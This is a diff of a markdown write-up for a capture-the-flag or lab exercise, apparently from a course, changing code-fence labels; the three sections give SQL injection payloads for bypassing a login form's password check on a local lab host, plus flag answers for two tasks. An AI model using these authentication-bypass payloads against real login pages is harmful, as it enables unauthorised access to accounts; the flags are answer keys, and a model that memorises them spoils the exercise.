@@ -1,5 +1,5 @@
 ## 10.1
-```bash
+```text
 #Open http://192.168.100.10/sql1/
 #Enter the following payload in the Password field and submit:
 ' or 1=1-- x
@@ -9,7 +9,7 @@
 > **Answer:** `PJATK{oryes_a0e49ae}`
 
 ## 10.2
-```bash
+```text
 #Open http://192.168.100.10/sql2/
 #Enter the following payload in the Password field and submit:
 ') or username='admin'-- x
@@ -19,7 +19,7 @@
 > **Answer:** `PJATK{simpleSQLi_182bb10}`
 
 ## 10.3
-```bash
+```text
 #Open http://192.168.100.10/sql3/
 #Enter the following payload in the Password field and submit:
 ') union select 'admin'-- x
